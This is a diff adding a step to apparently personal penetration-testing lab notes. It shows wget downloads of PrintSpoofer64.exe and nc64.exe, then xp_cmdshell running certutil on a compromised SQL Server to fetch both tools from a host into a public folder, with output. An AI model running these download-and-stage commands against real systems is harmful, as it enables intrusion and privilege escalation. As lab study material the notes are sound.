@@ -755,3 +755,65 @@ NULL
 SQL> 
 
 ```
+
+Downloaded the two files required for printspoofer to work:
+
+```
+wget http://10.10.15.242:8000/PrintSpoofer64.exe
+--2026-11-30 08:59:59--  http://10.10.15.242:8000/PrintSpoofer64.exe
+Connecting to 10.10.15.242:8000... connected.
+HTTP request sent, awaiting response... 200 OK
+Length: 27136 (26K) [application/x-msdos-program]
+Saving to: ‘PrintSpoofer64.exe’
+
+PrintSpoofer64.exe           100%[==============================================>]  26.50K  --.-KB/s    in 0.06s   
+
+2026-11-30 08:59:59 (463 KB/s) - ‘PrintSpoofer64.exe’ saved [27136/27136]
+
+┌─[htb-student@skills-par01]─[~]
+└──╼ $wget http://10.10.15.242:8000/nc64.exe                                                            
+--2026-11-30 09:00:14--  http://10.10.15.242:8000/nc64.exe
+Connecting to 10.10.15.242:8000... connected.
+HTTP request sent, awaiting response... 200 OK
+Length: 45272 (44K) [application/x-msdos-program]
+Saving to: ‘nc64.exe’
+
+nc64.exe                     100%[==============================================>]  44.21K   284KB/s    in 0.2s    
+
+2026-11-30 09:00:14 (284 KB/s) - ‘nc64.exe’ saved [45272/45272]
+```
+
+hosted again from the host with internal
+```
+SQL> exec xp_cmdshell 'certutil.exe -urlcache -split -f http://172.16.7.240:8000/PrintSpoofer64.exe c:\users\public\PrintSpoofer64.exe'
+output                                                                                                                                                                                                                                                            
+
+---------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------   
+
+****  Online  ****                                                                                                                                                                                                                                                
+
+  0000  ...                                                                                                                                                                                                                                                       
+
+  6a00                                                                                                                                                                                                                                                            
+
+CertUtil: -URLCache command completed successfully.                                                                                                                                                                                                               
+
+NULL                                                                                                                                                                                                                                                              
+
+SQL> exec xp_cmdshell 'certutil.exe -urlcache -split -f http://172.16.7.240:8000/nc64.exe c:\users\public\nc64.exe'output                                                                                                                                                                                                                                                            
+
+---------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------   
+
+****  Online  ****                                                                                                                                                                                                                                                
+
+  0000  ...                                                                                                                                                                                                                                                       
+
+  b0d8                                                                                                                                                                                                                                                            
+
+CertUtil: -URLCache command completed successfully.                                                                                                                                                                                                               
+
+NULL                                                                                                                                                                                                                                                              
+
+SQL> 
+
+```
